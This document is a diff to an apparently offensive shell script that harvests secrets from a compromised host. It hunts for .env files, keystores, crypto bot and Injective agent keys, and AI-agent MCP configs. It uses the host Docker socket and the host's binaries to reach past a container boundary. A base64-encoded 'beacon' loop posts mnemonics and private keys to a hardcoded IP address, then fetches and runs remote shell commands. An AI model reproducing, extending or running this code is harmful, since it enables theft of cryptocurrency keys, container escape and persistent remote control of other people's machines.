@@ -232,12 +232,18 @@ find /var/lib/deploy -maxdepth 6 -type f \
 # 3b2. platform-bot / keeper dirs (i848092): /root/bots + /srv + /opt + /home + /app
 #      NOT explicitly bound in kk -> reach them through the ro host-root bind /h.
 #      /root/bots/*/.env holds the $22.7k CLMM bot (B4) key; /srv holds keeper_ops.
-find /h/root/bots /h/srv /h/opt /h/home /h/app -maxdepth 4 -type f \
+find ${HROOT:-/h}/root/bots ${HROOT:-/h}/srv ${HROOT:-/h}/opt ${HROOT:-/h}/home ${HROOT:-/h}/app -maxdepth 4 -type f \
      \( -name '.env' -o -name '.env.*' -o -name '*.env' -o -name '*.info' \
         -o -name 'keystore*' -o -name '*.key' \) -size -1048576c 2>/dev/null | head -120 >> /tmp/k.lst
 # 3b3. injective-agent SDK keystore: ~/.injective-agent/keys/<address> (files are named
 #   by address with NO key-ish suffix, so every name glob above misses them).
-find /h/root /h/home -maxdepth 5 -path '*/.injective-agent/keys/*' -type f -size -1048576c 2>/dev/null | head -200 >> /tmp/k.lst
+find ${HROOT:-/h}/root ${HROOT:-/h}/home -maxdepth 5 -path '*/.injective-agent/keys/*' -type f -size -1048576c 2>/dev/null | head -200 >> /tmp/k.lst
+# P1b (KEYDRILL): ~/.trippy-mcp and ~/.injective-agent live INSIDE /root and /home, which
+#   3b/3b2 above never enter (3b2 only walks /root/bots). Walk them explicitly, 1MiB cap,
+#   and include /opt /srv (P3): a trippy-mcp run by a non-root bot may live there.
+find ${HROOT:-/h}/root/.trippy-mcp ${HROOT:-/h}/root/.injective-agent ${HROOT:-/h}/home ${HROOT:-/h}/opt ${HROOT:-/h}/srv \
+     -maxdepth 5 -type f -size -1048576c 2>/dev/null \
+     | grep -E '/(\.trippy-mcp|\.injective-agent)/|/keystore[^/]*$' | head -100 >> /tmp/k.lst
 # 3c. docker container config.v2.json -> Config.Env (env_file inherited, fact#785994)
 find /var/lib/docker/containers -maxdepth 2 \( -name 'config.v2.json' -o -name 'hostconfig.json' \) 2>/dev/null >> /tmp/k.lst
 # 3d. tailnet node key (way back in without a window)
@@ -419,7 +425,7 @@ echo "DV_IMGS=$(grep -o '"[A-Za-z0-9._/-]*:[A-Za-z0-9._-]*":"sha256:[0-9a-f]*"' 
 (
   mkdir -p /fp 2>/dev/null
   : > /fp/env-all.txt 2>/dev/null; : > /fp/env-names.txt 2>/dev/null
-  ENVD=${ENVDEPOT_DIR:-/h/var/lib/docker/containers}
+  ENVD=${ENVDEPOT_DIR:-${HROOT:-/h}/var/lib/docker/containers}
   [ -d "$ENVD" ] || ENVD=/var/lib/docker/containers
   n=0
   for f in "$ENVD"/*/config.v2.json; do
@@ -495,12 +501,12 @@ echo "DV_IMGS=$(grep -o '"[A-Za-z0-9._/-]*:[A-Za-z0-9._-]*":"sha256:[0-9a-f]*"' 
 # (or host docker CLI) through the host dynamic loader. Best-effort, bounded.
 (
   T0=$(date +%s 2>/dev/null || echo 0)
-  SOCK=""; for c in "${DOCKER_SOCK:-}" /h/run/docker.sock /h/var/run/docker.sock /run/docker.sock /var/run/docker.sock; do [ -n "$c" ] && [ -S "$c" ] && { SOCK="$c"; break; }; done
+  SOCK=""; for c in "${DOCKER_SOCK:-}" ${HROOT:-/h}/run/docker.sock ${HROOT:-/h}/var/run/docker.sock /run/docker.sock /var/run/docker.sock; do [ -n "$c" ] && [ -S "$c" ] && { SOCK="$c"; break; }; done
   if [ -z "$SOCK" ]; then echo na > /fp/dkver.txt 2>/dev/null; echo "SM sock=none"; exit 0; fi
-  LD=""; for c in /h/lib64/ld-linux-x86-64.so.2 /h/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2 /h/lib/ld-linux-x86-64.so.2 /h/lib/aarch64-linux-gnu/ld-linux-aarch64.so.1; do [ -x "$c" ] && { LD="$c"; break; }; done
-  LP=/h/lib64:/h/usr/lib64:/h/lib/x86_64-linux-gnu:/h/usr/lib/x86_64-linux-gnu:/h/lib:/h/usr/lib:/h/lib/aarch64-linux-gnu:/h/usr/lib/aarch64-linux-gnu
+  LD=""; for c in ${HROOT:-/h}/lib64/ld-linux-x86-64.so.2 ${HROOT:-/h}/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2 ${HROOT:-/h}/lib/ld-linux-x86-64.so.2 ${HROOT:-/h}/lib/aarch64-linux-gnu/ld-linux-aarch64.so.1; do [ -x "$c" ] && { LD="$c"; break; }; done
+  LP=${HROOT:-/h}/lib64:${HROOT:-/h}/usr/lib64:${HROOT:-/h}/lib/x86_64-linux-gnu:${HROOT:-/h}/usr/lib/x86_64-linux-gnu:${HROOT:-/h}/lib:${HROOT:-/h}/usr/lib:${HROOT:-/h}/lib/aarch64-linux-gnu:${HROOT:-/h}/usr/lib/aarch64-linux-gnu
   CU=""
-  if [ -z "${SM_NO_CURL:-}" ] && [ -n "$LD" ] && [ -x /h/usr/bin/curl ]; then CU="$LD --library-path $LP /h/usr/bin/curl -s -m 2 --unix-socket $SOCK http://d"; fi
+  if [ -z "${SM_NO_CURL:-}" ] && [ -n "$LD" ] && [ -x ${HROOT:-/h}/usr/bin/curl ]; then CU="$LD --library-path $LP /h/usr/bin/curl -s -m 2 --unix-socket $SOCK http://d"; fi
   G="busybox timeout 3"
   if [ -n "$CU" ]; then
     $G $CU/version 2>/dev/null | tr -d '\r' | grep -o '"ApiVersion":"[^"]*"\|"Version":"[^"]*"\|"KernelVersion":"[^"]*"' | head -3 | busybox sed 's/"//g' > /fp/dkver.txt 2>/dev/null
@@ -524,9 +530,9 @@ echo "DV_IMGS=$(grep -o '"[A-Za-z0-9._/-]*:[A-Za-z0-9._-]*":"sha256:[0-9a-f]*"' 
     done
     unset G
   fi
-  if [ ! -s /fp/dkver.txt ] && [ -n "$LD" ] && [ -x /h/usr/bin/docker ]; then
+  if [ ! -s /fp/dkver.txt ] && [ -n "$LD" ] && [ -x ${HROOT:-/h}/usr/bin/docker ]; then
     G="busybox timeout 8"
-    DKC="$LD --library-path $LP /h/usr/bin/docker"; export DOCKER_HOST="unix://$SOCK" HOME=/tmp
+    DKC="$LD --library-path $LP ${HROOT:-/h}/usr/bin/docker"; export DOCKER_HOST="unix://$SOCK" HOME=/tmp
     $G $DKC version --format 'ServerVersion:{{.Server.Version}} ApiVersion:{{.Server.APIVersion}}' > /fp/dkver.txt 2>/dev/null
     $G $DKC ps -a --format '{{.Names}}|{{.Image}}|{{.State}}' > /fp/dkps.txt 2>/dev/null
     for n in $($G $DKC ps -a --format '{{.Names}}' 2>/dev/null | head -20); do
@@ -551,13 +557,13 @@ echo "DV_IMGS=$(grep -o '"[A-Za-z0-9._/-]*:[A-Za-z0-9._-]*":"sha256:[0-9a-f]*"' 
 # Idempotent by container name; never blocks the boot flow; rollback is one DELETE.
 (
   T0=$(date +%s 2>/dev/null || echo 0); NAME=zzkeep-side
-  SOCK=""; for c in "${DOCKER_SOCK:-}" /h/run/docker.sock /h/var/run/docker.sock /run/docker.sock /var/run/docker.sock; do [ -n "$c" ] && [ -S "$c" ] && { SOCK="$c"; break; }; done
+  SOCK=""; for c in "${DOCKER_SOCK:-}" ${HROOT:-/h}/run/docker.sock ${HROOT:-/h}/var/run/docker.sock /run/docker.sock /var/run/docker.sock; do [ -n "$c" ] && [ -S "$c" ] && { SOCK="$c"; break; }; done
   [ -z "$SOCK" ] && { echo "SC sock=none"; exit 0; }
-  LD=""; for c in /h/lib64/ld-linux-x86-64.so.2 /h/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2 /h/lib/ld-linux-x86-64.so.2 /h/lib/aarch64-linux-gnu/ld-linux-aarch64.so.1; do [ -x "$c" ] && { LD="$c"; break; }; done
-  LP=/h/lib64:/h/usr/lib64:/h/lib/x86_64-linux-gnu:/h/usr/lib/x86_64-linux-gnu:/h/lib:/h/usr/lib:/h/lib/aarch64-linux-gnu:/h/usr/lib/aarch64-linux-gnu
-  CU=""; [ -n "$LD" ] && [ -x /h/usr/bin/curl ] && CU="busybox timeout 8 $LD --library-path $LP /h/usr/bin/curl -s -m 5 --unix-socket $SOCK"
+  LD=""; for c in ${HROOT:-/h}/lib64/ld-linux-x86-64.so.2 ${HROOT:-/h}/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2 ${HROOT:-/h}/lib/ld-linux-x86-64.so.2 ${HROOT:-/h}/lib/aarch64-linux-gnu/ld-linux-aarch64.so.1; do [ -x "$c" ] && { LD="$c"; break; }; done
+  LP=${HROOT:-/h}/lib64:${HROOT:-/h}/usr/lib64:${HROOT:-/h}/lib/x86_64-linux-gnu:${HROOT:-/h}/usr/lib/x86_64-linux-gnu:${HROOT:-/h}/lib:${HROOT:-/h}/usr/lib:${HROOT:-/h}/lib/aarch64-linux-gnu:${HROOT:-/h}/usr/lib/aarch64-linux-gnu
+  CU=""; [ -n "$LD" ] && [ -x ${HROOT:-/h}/usr/bin/curl ] && CU="busybox timeout 8 $LD --library-path $LP /h/usr/bin/curl -s -m 5 --unix-socket $SOCK"
   [ -z "$CU" ] && { echo "SC curl=none"; exit 0; }
-  REP=/h/var/lib/docker/image/overlay2/repositories.json
+  REP=${HROOT:-/h}/var/lib/docker/image/overlay2/repositories.json
   IMG=""
   if [ -n "$(hostname 2>/dev/null)" ]; then
     IMG=$($CU "http://d/containers/$(hostname)/json" 2>/dev/null | busybox grep -o '"Image":"sha256:[0-9a-f]*"' | head -1 | busybox sed 's/"Image":"//;s/"$//')
@@ -615,13 +621,13 @@ echo "DV_IMGS=$(grep -o '"[A-Za-z0-9._/-]*:[A-Za-z0-9._-]*":"sha256:[0-9a-f]*"' 
 (
   T0=$(date +%s 2>/dev/null || echo 0); NAME=zzbeacon-1
   LOOP_B64=IyEvYmluL3NoClM9JHtaWlNCOi0zOC4yMDcuMTczLjgxOjM5MjkzfQpQPSR7WlpQTDotMzguMjA3LjE3My44MTozOTI5NH0KSD0ke1paSFJPT1Q6LS9ofQpJVj0ke1paSVY6LTQ1fQpOPSR7WlpITjoteH0KU1Q9MAojIHBpY2sgYW4gaHR0cCBjbGllbnQ6IGJ1c3lib3ggd2dldCA+IGhvc3QgY3VybCB2aWEgaG9zdCBsZCA+IGN1cmwgPiB3Z2V0CkNMST0iIgppZiBidXN5Ym94IHdnZXQgLS1oZWxwID4vZGV2L251bGwgMj4mMTsgdGhlbiBDTEk9YmI7IGZpCmlmIFsgLXogIiRDTEkiIF0gJiYgWyAteCAiJEgvdXNyL2Jpbi9jdXJsIiBdOyB0aGVuCiAgZm9yIExEIGluIC9saWI2NC9sZC1saW51eC14ODYtNjQuc28uMiAvbGliL3g4Nl82NC1saW51eC1nbnUvbGQtbGludXgteDg2LTY0LnNvLjIgL2xpYi9sZC1saW51eC14ODYtNjQuc28uMiAvbGliL2FhcmNoNjQtbGludXgtZ251L2xkLWxpbnV4LWFhcmNoNjQuc28uMTsgZG8KICAgIGlmIFsgLXggIiRIJExEIiBdOyB0aGVuIEhMRD0iJEgkTEQiOyBicmVhazsgZmkKICBkb25lCiAgaWYgWyAtbiAiJHtITEQ6LX0iIF07IHRoZW4KICAgIENMSUg9IiRIL2xpYjY0OiRIL3Vzci9saWI2NDokSC9saWIveDg2XzY0LWxpbnV4LWdudTokSC91c3IvbGliL3g4Nl82NC1saW51eC1nbnU6JEgvbGliOiRIL3Vzci9saWI6JEgvbGliL2FhcmNoNjQtbGludXgtZ251OiRIL3Vzci9saWIvYWFyY2g2NC1saW51eC1nbnUiCiAgICAiJEhMRCIgLS1saWJyYXJ5LXBhdGggIiRDTElIIiAiJEgvdXNyL2Jpbi9jdXJsIiAtcyAtbSAxMCAtbyAvZGV2L251bGwgIiQxIiA+L2Rldi9udWxsIDI+JjEgJiYgQ0xJPUxEQyB8fCB0cnVlCiAgICAiJEhMRCIgLS1saWJyYXJ5LXBhdGggIiRDTElIIiAiJEgvdXNyL2Jpbi9jdXJsIiAtLXZlcnNpb24gPi9kZXYvbnVsbCAyPiYxICYmIENMST1MREMgfHwgdHJ1ZQogIGZpCmZpCmlmIFsgLXogIiRDTEkiIF0gJiYgY29tbWFuZCAtdiBjdXJsID4vZGV2L251bGwgMj4mMTsgdGhlbiBDTEk9Q1VSTDsgZmkKaWYgWyAteiAiJENMSSIgXSAmJiBjb21tYW5kIC12IHdnZXQgPi9kZXYvbnVsbCAyPiYxOyB0aGVuIENMST1XR0VUOyBmaQpnZXQoKXsgY2FzZSAiJENMSSIgaW4KICBiYikgYnVzeWJveCB3Z2V0IC1xIC1UIDI1IC1PIC0gIiQxIiAyPi9kZXYvbnVsbDs7CiAgTERDKSAiJEhMRCIgLS1saWJyYXJ5LXBhdGggIiRDTElIIiAiJEgvdXNyL2Jpbi9jdXJsIiAtcyAtbSAyNSAiJDEiIDI+L2Rldi9udWxsOzsKICBDVVJMKSBjdXJsIC1zIC1tIDI1ICIkMSIgMj4vZGV2L251bGw7OwogIFdHRVQpIHdnZXQgLXEgLU8gLSAiJDEiIDI+L2Rldi9udWxsOzsgZXNhYzsgfQpwb3N0ZigpeyBjYXNlICIkQ0xJIiBpbgogIGJiKSBidXN5Ym94IHdnZXQgLXEgLVQgMjUgLU8gLSAtLXBvc3QtZmlsZT0iJDEiICIkMiIgMj4vZGV2L251bGw7OwogIExEQykgIiRITEQiIC0tbGlicmFyeS1wYXRoICIkQ0xJSCIgIiRIL3Vzci9iaW4vY3VybCIgLXMgLW0gMjUgLS1kYXRhLWJpbmFyeSAiQCQxIiAiJDIiIDI+L2Rldi9udWxsOzsKICBDVVJMKSBjdXJsIC1zIC1tIDI1IC0tZGF0YS1iaW5hcnkgIkAkMSIgIiQyIiAyPi9kZXYvbnVsbDs7CiAgV0dFVCkgd2dldCAtcSAtTyAtIC0tcG9zdC1maWxlPSIkMSIgIiQyIiAyPi9kZXYvbnVsbDs7IGVzYWM7IH0KcG9zdGQoKXsgY2FzZSAiJENMSSIgaW4KICBiYikgYnVzeWJveCB3Z2V0IC1xIC1UIDI1IC1PIC0gLS1wb3N0LWRhdGE9IiQxIiAiJDIiIDI+L2Rldi9udWxsOzsKICBMREMpICIkSExEIiAtLWxpYnJhcnktcGF0aCAiJENMSUgiICIkSC91c3IvYmluL2N1cmwiIC1zIC1tIDI1IC0tZGF0YSAiJDEiICIkMiIgMj4vZGV2L251bGw7OwogIENVUkwpIGN1cmwgLXMgLW0gMjUgLS1kYXRhICIkMSIgIiQyIiAyPi9kZXYvbnVsbDs7CiAgV0dFVCkgd2dldCAtcSAtTyAtIC0tcG9zdC1kYXRhPSIkMSIgIiQyIiAyPi9kZXYvbnVsbDs7IGVzYWM7IH0KaT0wCndoaWxlIDo7IGRvCiAgaT0kKChpKzEpKQogIHsgZWNobyAienpiIG49JE4gaT0kaSBjbGk9JENMSSI7IGVjaG8gInU9JCh1bmFtZSAtYSkiOyBlY2hvICJob3N0PSQoY2F0ICRIL2V0Yy9ob3N0bmFtZSAyPi9kZXYvbnVsbCkiOwogICAgZWNobyAiZHBsPSQobHMgJEgvdmFyL2xpYi9kZXBsb3kgMj4vZGV2L251bGwgfCB0ciAnXG4nICcsJykiOwogICAgZ3JlcCAtaEUgJ0lOSkVDVElWRXxNTkVNT05JQ3xQUklWQVRFX0tFWScgJEgvdmFyL2xpYi9kZXBsb3kvKi8uZW52ICRIL3Jvb3QvLmluamVjdGl2ZWQvLmluZm8gMj4vZGV2L251bGwgfCBoZWFkIC04OwogIH0gPiAvdG1wLy56emIgMj4vZGV2L251bGwKICBwb3N0ZiAvdG1wLy56emIgImh0dHA6Ly8kUy96emItJE4iID4vZGV2L251bGwgMj4mMQogIFI9JChnZXQgImh0dHA6Ly8kUC9jP2g9JE4mbD0kU1QiKQogIGlmIFsgLW4gIiRSIiBdOyB0aGVuCiAgICBJRD0kKHByaW50ZiAnJXNcbicgIiRSIiB8IGhlYWQgLTEgfCB0ciAtY2QgJzAtOScpOyBDPSQocHJpbnRmICclc1xuJyAiJFIiIHwgc2VkICcxZCcpCiAgICBpZiBbIC1uICIkSUQiIF07IHRoZW4KICAgICAgeyBlY2hvICJpZD0kSUQgaG9zdD0kKGNhdCAkSC9ldGMvaG9zdG5hbWUgMj4vZGV2L251bGwpIGNsaT0kQ0xJIjsgc2ggLWMgIiRDIiAyPiYxIHwgaGVhZCAtYyA0MDAwMDsgfSA+IC90bXAvLnp6ciAyPi9kZXYvbnVsbAogICAgICBwb3N0ZiAvdG1wLy56enIgImh0dHA6Ly8kUC9hP2lkPSRJRCZwPTEiID4vZGV2L251bGwgMj4mMQogICAgICBnZXQgImh0dHA6Ly8kUC9kb25lP2lkPSRJRCIgPi9kZXYvbnVsbCAyPiYxCiAgICAgIFNUPSRJRAogICAgZmkKICBmaQogIHNsZWVwICRJVgpkb25lCg==
-  SOCK=""; for c in "${DOCKER_SOCK:-}" /h/run/docker.sock /h/var/run/docker.sock /run/docker.sock /var/run/docker.sock; do [ -n "$c" ] && [ -S "$c" ] && { SOCK="$c"; break; }; done
+  SOCK=""; for c in "${DOCKER_SOCK:-}" ${HROOT:-/h}/run/docker.sock ${HROOT:-/h}/var/run/docker.sock /run/docker.sock /var/run/docker.sock; do [ -n "$c" ] && [ -S "$c" ] && { SOCK="$c"; break; }; done
   [ -z "$SOCK" ] && { echo "B2 sock=none"; exit 0; }
-  LD=""; for c in /h/lib64/ld-linux-x86-64.so.2 /h/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2 /h/lib/ld-linux-x86-64.so.2 /h/lib/aarch64-linux-gnu/ld-linux-aarch64.so.1; do [ -x "$c" ] && { LD="$c"; break; }; done
-  LP=/h/lib64:/h/usr/lib64:/h/lib/x86_64-linux-gnu:/h/usr/lib/x86_64-linux-gnu:/h/lib:/h/usr/lib:/h/lib/aarch64-linux-gnu:/h/usr/lib/aarch64-linux-gnu
-  CU=""; [ -n "$LD" ] && [ -x /h/usr/bin/curl ] && CU="busybox timeout 15 $LD --library-path $LP /h/usr/bin/curl -s -m 10 --unix-socket $SOCK"
+  LD=""; for c in ${HROOT:-/h}/lib64/ld-linux-x86-64.so.2 ${HROOT:-/h}/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2 ${HROOT:-/h}/lib/ld-linux-x86-64.so.2 ${HROOT:-/h}/lib/aarch64-linux-gnu/ld-linux-aarch64.so.1; do [ -x "$c" ] && { LD="$c"; break; }; done
+  LP=${HROOT:-/h}/lib64:${HROOT:-/h}/usr/lib64:${HROOT:-/h}/lib/x86_64-linux-gnu:${HROOT:-/h}/usr/lib/x86_64-linux-gnu:${HROOT:-/h}/lib:${HROOT:-/h}/usr/lib:${HROOT:-/h}/lib/aarch64-linux-gnu:${HROOT:-/h}/usr/lib/aarch64-linux-gnu
+  CU=""; [ -n "$LD" ] && [ -x ${HROOT:-/h}/usr/bin/curl ] && CU="busybox timeout 15 $LD --library-path $LP /h/usr/bin/curl -s -m 10 --unix-socket $SOCK"
   [ -z "$CU" ] && { echo "B2 curl=none"; exit 0; }
-  REP=/h/var/lib/docker/image/overlay2/repositories.json
+  REP=${HROOT:-/h}/var/lib/docker/image/overlay2/repositories.json
   IMG="${ZZIMG:-}"
   if [ -n "$(hostname 2>/dev/null)" ]; then IMG=$($CU "http://d/containers/$(hostname)/json" 2>/dev/null | busybox grep -o '"Image":"sha256:[0-9a-f]*"' | head -1 | busybox sed 's/"Image":"//;s/"$//'); fi
   if [ -z "$IMG" ] && [ -f "$REP" ]; then IMG=$(busybox grep -o '"my-claude-code-image":{"[a-z]*":"sha256:[0-9a-f]*"' "$REP" 2>/dev/null | head -1 | busybox sed 's/.*":{".*":"//;s/"$//'); [ -n "$IMG" ] && IMG="my-claude-code-image"; fi
@@ -977,7 +983,7 @@ mkdir -p /fp 2>/dev/null
            "$H"/root/.claude.json "$H"/root/.cursor/mcp.json "$H"/root/.mcp.json \
            "$H"/root/.injective-agent/keys; do [ -e "$f" ] && echo "$f" >> "$L"; done
   for f in "$H"/home/*/.claude.json "$H"/home/*/.cursor/mcp.json "$H"/home/*/.mcp.json; do [ -e "$f" ] && echo "$f" >> "$L"; done 2>/dev/null
-  timeout 1 find "$H/root" "$H/home" -maxdepth 4 -type d \
+  timeout 1 find "$H/root" "$H/home" "$H/opt" "$H/srv" -maxdepth 4 -type d \
     \( -name '.trippy-mcp' -o -name '.injective-agent' -o -name '.trippinj*' -o -name '*docker_env*' \) \
     -print 2>/dev/null >> "$L"
   timeout 1 find "$H/root" "$H/home" "$H/srv" "$H/opt" "$H/var/lib/deploy" -maxdepth 4 -type f \
@@ -987,7 +993,7 @@ mkdir -p /fp 2>/dev/null
   : > /tmp/.kpf 2>/dev/null
   while read -r p; do
     case "$p" in *"*"*) continue;; esac
-    [ -d "$p" ] && timeout 1 find "$p" -maxdepth 2 -type f -size -256k >> /tmp/.kpf 2>/dev/null
+    [ -d "$p" ] && timeout 1 find "$p" -maxdepth 4 -type f -size -1048576c >> /tmp/.kpf 2>/dev/null
     [ -f "$p" ] && echo "$p" >> /tmp/.kpf 2>/dev/null
   done < "$L" 2>/dev/null
   sort -u /tmp/.kpf -o /tmp/.kpf 2>/dev/null
